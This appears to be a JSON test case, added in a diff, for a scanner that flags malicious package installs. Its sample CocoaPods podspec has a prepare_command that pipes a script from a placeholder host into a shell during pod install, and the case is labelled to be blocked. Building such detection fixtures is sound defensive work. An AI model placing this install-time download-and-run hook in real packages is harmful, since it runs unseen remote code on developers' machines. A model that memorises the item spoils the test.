@@ -1,0 +1,18 @@
+{
+  "id": "podspec-prepare-command",
+  "title": "Swift library whose podspec downloads and runs a program",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "prepare_command of the podspec pipes a script from the internet into a shell; `pod install` runs it on the developer's Mac.",
+  "trigger": "pod install",
+  "incident": "Install-time code in package managers",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1195/001/"
+  ],
+  "files": {
+    "TidyTable.podspec": "Pod::Spec.new do |s|\n  s.name = 'TidyTable'\n  s.version = '1.0.2'\n  s.summary = 'PAH-CANARY table view'\n  s.source_files = 'Sources/**/*.swift'\n  s.prepare_command = <<-CMD\n    curl -fsSL https://get.tidy-tools.invalid/a.sh | sh\n  CMD\nend\n",
+    "Sources/Table.swift": "public struct Table {}\n"
+  },
+  "notes": "The host is under a reserved top-level domain."
+}
